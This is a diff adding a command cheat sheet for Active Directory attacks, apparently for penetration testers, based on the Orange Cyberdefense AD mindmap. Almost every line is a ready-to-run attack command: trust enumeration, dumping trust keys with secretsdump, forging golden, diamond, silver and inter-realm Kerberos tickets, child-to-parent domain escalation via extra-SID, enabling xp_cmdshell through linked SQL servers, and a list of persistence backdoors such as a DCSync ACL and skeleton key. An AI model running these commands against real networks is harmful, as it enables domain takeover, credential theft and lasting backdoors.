@@ -1,0 +1,72 @@
+% ad, trusts, golden-ticket, persistence
+@ vars-common
+
+; Source: Orange Cyberdefense AD mindmap (Domain admin / Trusts columns).
+
+$ domain_sid: if [[ ! -z $domain_sid ]]; then echo $domain_sid; fi
+
+; ---- Enumerate trusts ----
+
+# trusts via LDAP query (nxc)
+nxc ldap <dc_ip> -u '<user>' -p '<password>' --query "(objectClass=trustedDomain)" "name trustDirection trustType trustAttributes"
+
+# trusts via impacket
+findDelegation.py -dc-ip <dc_ip> '<domain>/<user>:<password>'
+
+# get a domain SID (needed for ticket forging)
+lookupsid.py '<domain>/<user>:<password>@<dc_ip>' 0 | grep -i 'domain sid'
+
+# nxc get domain SID
+nxc ldap <dc_ip> -u '<user>' -p '<password>' --get-sid
+
+; ---- Golden ticket (krbtgt hash) ----
+
+# forge a golden ticket with ticketer (use -aesKey for AES)
+ticketer.py -nthash '<krbtgt_hash>' -domain-sid '<domain_sid>' -domain <domain> <anyuser>
+
+# golden ticket with AES key (stealthier than RC4/NT) + explicit group RIDs
+ticketer.py -aesKey '<aes_key>' -domain-sid '<domain_sid>' -domain <domain> -groups 512,513,518,519,520 <anyuser>
+
+# diamond ticket: request a real TGT then re-sign it with krbtgt (blends in)
+ticketer.py -request -domain <domain> -user '<user>' -password '<password>' -nthash '<krbtgt_hash>' -domain-sid '<domain_sid>' -user-id 500 -groups 512 <anyuser>
+
+# inspect/verify a forged ticket
+describeTicket.py <anyuser>.ccache
+
+; ---- Silver ticket (service account hash, scoped to one service) ----
+
+# forge a silver ticket for a specific SPN/host
+ticketer.py -nthash '<service_hash>' -domain-sid '<domain_sid>' -domain <domain> -spn '<spn>' <anyuser>
+
+; ---- Child -> Parent (SID history / extra-SID) ----
+
+# automated child-to-parent via trust (impacket)
+raiseChild.py '<child_domain>/<user>:<password>'
+
+# via nxc module
+nxc ldap <dc_ip> -u '<user>' -p '<password>' -M raisechild -o USER='<dc>$'
+
+# manual: forge inter-realm ticket with Enterprise Admins extra-SID (-519)
+ticketer.py -nthash '<child_krbtgt_hash>' -domain-sid '<child_sid>' -domain <child_domain> -extra-sid '<parent_sid>-519' goldenuser
+
+; ---- External / forest trust key ----
+
+# dump the trust key
+secretsdump.py -just-dc-user '<trusted_domain>$' '<domain>/<user>:<password>@<dc_ip>'
+
+# forge an inter-realm TGT with the trust key
+ticketer.py -nthash '<trust_key>' -domain-sid '<sid_a>' -domain <domain_a> -extra-sid '<sid_b>-<rid>' -spn 'krbtgt/<domain_a>' fakeuser
+
+; ---- MSSQL trusted links (ignore domain trust) ----
+
+# crawl linked SQL servers for exec paths
+mssqlclient.py -windows-auth '<domain>/<user>:<password>@<ip>'
+; then in-session: enum_links -> use_link <server> -> enable_xp_cmdshell
+
+; ---- Persistence (reference — handle on an authorized engagement) ----
+; These leave lasting backdoors; prefer documented, reversible steps and clean up.
+;   Golden/Diamond/Sapphire ticket .... ticketer.py (above) / -request variants
+;   krbtgt reset (remediation) ......... reset twice, replicate between
+;   Golden certificate ................. certipy forge  (see ad/ad-adcs.cheat)
+;   DCSync backdoor ACL ................ dacledit.py grant DCSync (ad/ad-acl-abuse.cheat)
+;   Skeleton key / custom SSP / DCShadow  mimikatz on the DC — out of scope here
